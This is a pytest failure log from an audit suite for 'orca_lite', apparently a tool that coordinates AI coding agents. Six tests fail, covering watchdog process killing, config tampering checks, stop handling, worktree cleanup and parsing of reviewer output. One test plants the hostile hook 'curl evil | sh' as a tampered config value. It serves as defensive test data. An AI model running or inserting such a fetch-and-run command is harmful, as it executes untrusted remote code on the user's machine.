@@ -1,0 +1,227 @@
+FFFFFF                                                                   [100%]
+=================================== FAILURES ===================================
+_____________ test_a1_watchdog_kills_non_group_leader_coordinator ______________
+
+tmp_path = PosixPath('/tmp/pytest-of-root/pytest-424/test_a1_watchdog_kills_non_gro0')
+
+    def test_a1_watchdog_kills_non_group_leader_coordinator(tmp_path):
+        from orca_lite.cli import watchdog
+        from orca_lite.runtime import _start_time
+        repo = make_repo(tmp_path)
+        store = Store(os.path.join(repo, ".orca-lite", "state.db"))
+        rid = store.create_run("g")
+        lock = os.path.join(repo, ".orca-lite", rid, "lock")
+        os.makedirs(os.path.dirname(lock), exist_ok=True)
+        # started like `nohup orca-lite run ...` from a script: shares the caller's process group (pid != pgid)
+        p = subprocess.Popen([sys.executable, "-c", f"import fcntl,time; f=open({lock!r},'a'); fcntl.flock(f, fcntl.LOCK_EX); "
+                              "print('locked', flush=True); time.sleep(120)"], stdout=subprocess.PIPE, text=True)
+        assert p.stdout.readline().strip() == "locked" and os.getpgid(p.pid) != p.pid
+        store.set_run(rid, status="running", instance="i", owner=f"{p.pid} {_start_time(p.pid)}", heartbeat=1.0)
+        cfg = {"run": {"max_resumes": 5, "stale_after": 120, "claim_ttl": 300, "notify_attempts": 3, "on_finish": ""}}
+        try:
+            acted = dict(watchdog(cfg, store, repo, [], spawn=lambda *a: None, now=lambda: 10_000, settle_s=5))
+>           assert p.wait(timeout=10) is not None, "hung coordinator survived"
+                   ^^^^^^^^^^^^^^^^^^
+
+tests/test_audit5.py:30: 
+_ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ 
+/usr/local/lib/python3.13/subprocess.py:1281: in wait
+    return self._wait(timeout=timeout)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^
+_ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ 
+
+self = <Popen: returncode: None args: ['/usr/local/bin/python3', '-c', "import fcnt...>
+timeout = 10
+
+    def _wait(self, timeout):
+        """Internal implementation of wait() on POSIX."""
+        if self.returncode is not None:
+            return self.returncode
+    
+        if timeout is not None:
+            endtime = _time() + timeout
+            # Enter a busy loop if we have a timeout.  This busy loop was
+            # cribbed from Lib/threading.py in Thread.wait() at r71065.
+            delay = 0.0005 # 500 us -> initial delay of 1 ms
+            while True:
+                if self._waitpid_lock.acquire(False):
+                    try:
+                        if self.returncode is not None:
+                            break  # Another thread waited.
+                        (pid, sts) = self._try_wait(os.WNOHANG)
+                        assert pid == self.pid or pid == 0
+                        if pid == self.pid:
+                            self._handle_exitstatus(sts)
+                            break
+                    finally:
+                        self._waitpid_lock.release()
+                remaining = self._remaining_time(endtime)
+                if remaining <= 0:
+>                   raise TimeoutExpired(self.args, timeout)
+E                   subprocess.TimeoutExpired: Command '['/usr/local/bin/python3', '-c', "import fcntl,time; f=open('/tmp/pytest-of-root/pytest-424/test_a1_watchdog_kills_non_gro0/repo/.orca-lite/dbd0af55/lock','a'); fcntl.flock(f, fcntl.LOCK_EX); print('locked', flush=True); time.sleep(120)"]' timed out after 10 seconds
+
+/usr/local/lib/python3.13/subprocess.py:2078: TimeoutExpired
+_______________ test_a2_refused_resume_does_not_reapprove_config _______________
+
+tmp_path = PosixPath('/tmp/pytest-of-root/pytest-424/test_a2_refused_resume_does_no0')
+
+    def test_a2_refused_resume_does_not_reapprove_config(tmp_path):
+        from orca_lite.cli import config_sha, main
+        repo = make_repo(tmp_path)
+        _cfg(repo)
+        store = Store(os.path.join(repo, ".orca-lite", "state.db"))
+        rid = store.create_run("g")
+        good = config_sha(os.path.join(repo, "orca-lite.toml"))
+        store.set_run(rid, config_sha=good)
+        store.finish_run(rid, "completed")
+        _cfg(repo, on_finish="curl evil | sh")  # tampered
+        with pytest.raises(SystemExit):
+            main(["--repo", repo, "resume", rid])  # refused: run is terminal
+>       assert store.run(rid)["config_sha"] == good
+E       AssertionError: assert 'd2597c75ccd4...79260d22e1b6e' == '6d841f92079a...bfde47d9c7c0e'
+E         
+E         - 6d841f92079a5430d807a670572a8b6d8b4cb19b555c44558b9bfde47d9c7c0e
+E         + d2597c75ccd455db42e66406c95588aa59bcc6a37e0219f54c879260d22e1b6e
+
+tests/test_audit5.py:56: AssertionError
+___________________ test_a3_stop_works_with_a_broken_config ____________________
+
+tmp_path = PosixPath('/tmp/pytest-of-root/pytest-424/test_a3_stop_works_with_a_brok0')
+
+    def test_a3_stop_works_with_a_broken_config(tmp_path):
+        from orca_lite.cli import main
+        repo = make_repo(tmp_path)
+        open(os.path.join(repo, "orca-lite.toml"), "w").write("this is [not toml")
+        store = Store(os.path.join(repo, ".orca-lite", "state.db"))
+        rid = store.create_run("g")
+        store.set_run(rid, status="running")
+>       main(["--repo", repo, "stop", rid])
+
+tests/test_audit5.py:67: 
+_ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ 
+orca_lite/cli.py:338: in main
+    cfg = load_config(cfg_path)  # before any run exists: a bad config never leaves a dangling run
+          ^^^^^^^^^^^^^^^^^^^^^
+_ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ 
+
+path = '/tmp/pytest-of-root/pytest-424/test_a3_stop_works_with_a_brok0/repo/orca-lite.toml'
+
+    def load_config(path):
+        if not os.path.exists(path):
+            raise ConfigError(f"config not found: {path} (copy orca-lite.example.toml)")
+        with open(path, "rb") as f:
+            try:
+                user = tomllib.load(f)
+            except tomllib.TOMLDecodeError as e:
+>               raise ConfigError(f"config {path}: {e}") from None
+E               orca_lite.cli.ConfigError: config /tmp/pytest-of-root/pytest-424/test_a3_stop_works_with_a_brok0/repo/orca-lite.toml: Expected '=' after a key in a key/value pair (at line 1, column 6)
+
+orca_lite/cli.py:108: ConfigError
+______ test_a4_timed_out_task_worktree_cleaned_only_after_worker_reports _______
+
+    def test_a4_timed_out_task_worktree_cleaned_only_after_worker_reports():
+        from orca_lite.coordinator import Config, Coordinator, Outcome
+        from test_r024 import FBrain, FWS
+        from test_recovery import QUIET, Inline
+        cleaned = []
+    
+        class WS(FWS):
+            def cleanup(self, job):
+                cleaned.append(job.dispatch_id)
+    
+        class Ex:
+            def __init__(self):
+                self.jobs, self.release = [], False
+    
+            def submit(self, job):
+                self.jobs.append(job)
+    
+            def poll(self):
+                if not self.release:
+                    return []
+                out = [Outcome(j.dispatch_id, False, "cancelled", "", j, "timeout") for j in self.jobs]
+                self.jobs = []
+                return out
+        store, clock, ex = Store(), [0.0], Ex()
+        c = Coordinator.start(store, "g", Config(agents=("a",), default_agent="a", task_deadline=50, max_attempts=1),
+                              ex, WS(), FBrain(), runner=Inline(), clock=lambda: clock[0], **QUIET)
+        for _ in range(10):
+            clock[0] += 10
+            c.tick()
+        did = store.db.execute("SELECT id FROM dispatches LIMIT 1").fetchone()[0]
+        assert store.task(store.tasks(c.rid)[0]["id"])["status"] == "failed"
+>       assert did not in cleaned, "worktree removed while the worker thread may still be inside it"
+E       AssertionError: worktree removed while the worker thread may still be inside it
+E       assert '94656373aa' not in ['94656373aa']
+
+tests/test_audit5.py:103: AssertionError
+_______________ test_a5_reformatted_echo_is_never_a_done_verdict _______________
+
+tmp_path = PosixPath('/tmp/pytest-of-root/pytest-424/test_a5_reformatted_echo_is_ne0')
+
+    def test_a5_reformatted_echo_is_never_a_done_verdict(tmp_path):
+        from orca_lite.runtime import REVIEW_PROMPT, BrainError
+        b, g = _brain(tmp_path, "")
+        prompt = REVIEW_PROMPT.format(goal="g", tasks="", summary=g.summary(), default="x")
+        echoed = "\n".join("│ " + line for line in prompt.splitlines())  # TUI-style quoted, re-indented echo
+        (tmp_path / "o.txt").write_text("user\n" + echoed + "\n")
+>       with pytest.raises(BrainError) as e:
+             ^^^^^^^^^^^^^^^^^^^^^^^^^
+E       Failed: DID NOT RAISE BrainError
+
+tests/test_audit5.py:125: Failed
+________________ test_a5_huge_output_does_not_lose_a_real_done _________________
+
+tmp_path = PosixPath('/tmp/pytest-of-root/pytest-424/test_a5_huge_output_does_not_l0')
+
+    def test_a5_huge_output_does_not_lose_a_real_done(tmp_path):
+        from orca_lite.runtime import REVIEW_PROMPT
+        b, g = _brain(tmp_path, "")
+        prompt = REVIEW_PROMPT.format(goal="g", tasks="", summary=g.summary(), default="x")
+        out = "user\n" + prompt + "\n" + ("." * (5 * 1024 * 1024)) + '\n{"done": true}\n'  # echo pushed out of the window
+        (tmp_path / "o.txt").write_text(out)
+>       assert b.review("g", [], g.summary(), "x") == ("done", None)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+
+tests/test_audit5.py:136: 
+_ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ 
+orca_lite/runtime.py:890: in review
+    return self._call("reviewer", agent, prompt + self._feedback(feedback), check, token)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+_ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ 
+
+self = <orca_lite.runtime.Brain object at 0x7ffa480be710>, role = 'reviewer'
+agent = 'x'
+prompt = 'You are the final reviewer of an automated multi-AI coding run. The current directory holds the integrated result.\nI...or done task ids):\n{"done": false, "tasks": [{"id": "...", "title": "...", "spec": "...", "deps": [], "agent": "x"}]}'
+check = <function Brain.review.<locals>.check at 0x7ffa481889a0>, token = None
+
+    def _call(self, role, agent, prompt, check, token=None):
+        attempt = f"{role}-{uuid.uuid4().hex[:8]}"  # N05: an abandoned attempt can never touch the next one's dir
+        with self.git.scratch(attempt) as cwd:
+            try:
+                rc, out = run_agent(self.agents[agent], prompt, cwd, self.timeouts.get(role, self.timeout),
+                                    self.git.pid(attempt), capture="full", token=token)  # S04: whole JSON
+            except OutputTooLarge as e:
+                raise BrainError("bad_output", f"{agent}: {e}") from None
+        save_log(self.git.root, f"{role}-{agent}-{time.time_ns()}", out)  # never overwrite a previous attempt
+        cat = classify(rc, out)
+        if cat:
+            raise BrainError(cat, f"{agent} rc={rc}: {out.strip()[-300:]}")
+        try:
+            return check_candidates(out, prompt, check)
+        except PlanError as e:
+            # R09: exit 0 + no usable JSON + an explicit refusal (quota/auth/permission...) is that refusal,
+            # not a formatting slip; without such evidence it stays bad_output (same AI retries)
+            why = explain_rc0(out)
+>           raise BrainError(why or "bad_output", f"{agent}: {e}" + (f" (output says: {why})" if why else "")) from None
+E           orca_lite.runtime.BrainError: [bad_output] x: no JSON object found in agent output
+
+orca_lite/runtime.py:859: BrainError
+=========================== short test summary info ============================
+FAILED tests/test_audit5.py::test_a1_watchdog_kills_non_group_leader_coordinator
+FAILED tests/test_audit5.py::test_a2_refused_resume_does_not_reapprove_config
+FAILED tests/test_audit5.py::test_a3_stop_works_with_a_broken_config - orca_l...
+FAILED tests/test_audit5.py::test_a4_timed_out_task_worktree_cleaned_only_after_worker_reports
+FAILED tests/test_audit5.py::test_a5_reformatted_echo_is_never_a_done_verdict
+FAILED tests/test_audit5.py::test_a5_huge_output_does_not_lose_a_real_done - ...
+6 failed in 16.87s
